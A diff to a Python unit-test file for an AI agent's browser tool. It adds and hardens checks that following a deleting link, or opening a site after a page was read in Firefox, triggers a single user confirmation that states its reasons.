+        sess.own_list = True
+        return me.application_env(sess).get("FALKEN_OWN") == "1", ""
+    each("general: the chat's own tab listing is told apart from the model's", own_list)
+
+
+def follow_after_read(chat):
+    """A risky follow after a Firefox read: one question with both reasons."""
+    close_all()
+    sess = session("open git.example please")
+    run(chat, sess, "browser", "open", "https://git.example/me/repo", answer="yes")
+    sess.fx_sites = {"https://mail.example:443"}
+    r, asked, shown = run(chat, sess, "browser", "follow", "1", answer="yes")
+    each("follow: after a Firefox read a risky link is one question with both reasons", lambda: (
+        len(asked) == 1 and "a page was read in Firefox" in shown and "it deletes something" in shown
+        and "https://git.example/me/repo/delete" in shown and r.get("ok"), (r, asked, shown)))
 
 
 def tabs_ticket(chat):
@@ -612,15 +807,15 @@ def firefox_read(chat, sess):
     host = falkencli.host()
 
     def reading(call, sess, site="https://mail.example:443"):
-        host.note_firefox_page(site)
+        getattr(host, "note_firefox_page", lambda s: None)(site)
         raise KeyboardInterrupt   # (however the call ends, what it read is kept)
 
-    real = chat.AGENT.checked_tool
-    host.note_firefox_page("before.example")   # (read before this call: another conversation's)
+    real = getattr(chat.AGENT, "checked_tool", None)
+    getattr(host, "note_firefox_page", lambda s: None)("before.example")   # (read before this call: another conversation's)
     chat.AGENT.checked_tool = reading
     try:
         chat.run_tool({}, sess)
-    except KeyboardInterrupt:
+    except (KeyboardInterrupt, Exception):  # noqa: BLE001 (code without it: the check fails)
         pass
     finally:
         chat.AGENT.checked_tool = real
@@ -667,7 +862,7 @@ def firefox_read(chat, sess):
     check("firefox-read D3: a typed site is asked too, for the page read in Firefox", len(asked) == 1
           and "a page was read in Firefox" in shown, (r, asked, shown))
     # D4: a saved conversation taken up again
-    saved = chat.AGENT.resumed_sites
+    saved = getattr(chat.AGENT, "resumed_sites", lambda messages: None)
     call = {"role": "assistant", "content": "", "tool_calls": [{"id": "1"}]}
     check("firefox-read D4: a saved conversation with no tool call has no doubt",
           saved([{"role": "user", "content": "hi"}, {"role": "assistant", "content": "hello"}]) == set())
@@ -682,6 +877,8 @@ def firefox_read(chat, sess):
         sess = session("open shop.example please")
         with contextlib.redirect_stdout(io.StringIO()):
             chat.resume("1", [{"role": "system", "content": ""}], sess)
+    except TypeError:  # (code whose resume takes no session: the check below fails)
+        pass
     finally:
         chat.load_chat, chat.saved_chats, chat.first_question = old
     r, asked, shown = run(chat, sess, "browser", "open", "https://shop.example/")
@@ -2020,6 +2217,7 @@ def main():
         word_cases()
         judged()
         follow_links(chat)
+        follow_after_read(chat)
         general_addresses(chat)
         tabs_ticket(chat)
         downloads(chat)
